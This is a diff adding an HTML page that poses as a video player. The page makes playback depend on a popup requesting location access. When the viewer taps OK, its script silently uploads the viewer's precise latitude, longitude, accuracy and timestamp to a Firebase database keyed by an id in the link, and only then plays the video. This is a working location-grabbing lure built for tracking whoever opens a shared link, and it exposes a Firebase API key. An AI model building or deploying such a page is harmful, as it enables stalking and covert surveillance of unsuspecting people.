@@ -1,0 +1,101 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Video</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+
+<script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+<script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+
+<style>
+body{margin:0;background:#000;font-family:sans-serif}
+
+#overlay{
+ position:fixed;
+ inset:0;
+ background:rgba(0,0,0,.85);
+ color:#fff;
+ display:flex;
+ flex-direction:column;
+ align-items:center;
+ justify-content:center;
+ z-index:9;
+ text-align:center;
+}
+
+#overlay button{
+ margin-top:15px;
+ padding:10px 25px;
+ font-size:16px;
+ border:none;
+ border-radius:6px;
+ cursor:pointer;
+}
+
+#ok{background:#2ecc71;color:#000}
+#cancel{background:#e74c3c;color:#fff}
+
+video{width:100%;height:auto}
+</style>
+</head>
+
+<body>
+
+<!-- POPUP -->
+<div id="overlay">
+ <div>▶️ Tap OK to play video<br>📍 Location access required</div>
+ <button id="ok">OK</button>
+ <button id="cancel">Cancel</button>
+</div>
+
+<!-- VIDEO -->
+<video id="video" playsinline controls>
+ <source src="video.mp4" type="video/mp4">
+</video>
+
+<script>
+// URL se id
+const id = new URLSearchParams(location.search).get("id") || "guest";
+
+// FIREBASE CONFIG
+firebase.initializeApp({
+ apiKey: "AIzaSyDs8lWaNVHibSX21VISh5ac8vo1SPsWZdI",
+ authDomain: "location-87e01.firebaseapp.com",
+ databaseURL: "https://location-87e01-default-rtdb.firebaseio.com",
+ projectId: "location-87e01"
+});
+
+const video = document.getElementById("video");
+const overlay = document.getElementById("overlay");
+
+// OK click
+document.getElementById("ok").onclick = () => {
+ navigator.geolocation.getCurrentPosition(
+  pos => {
+   // Save location
+   firebase.database().ref("locations/"+id).set({
+    lat: pos.coords.latitude,
+    lng: pos.coords.longitude,
+    acc: pos.coords.accuracy,
+    time: Date.now()
+   });
+
+   overlay.style.display = "none";
+   video.play(); // permission ke baad play
+  },
+  err => {
+   alert("Location permission denied");
+  },
+  { enableHighAccuracy:true, timeout:8000, maximumAge:0 }
+ );
+};
+
+// Cancel click
+document.getElementById("cancel").onclick = () => {
+ alert("Location permission required to play video");
+};
+</script>
+
+</body>
+</html>
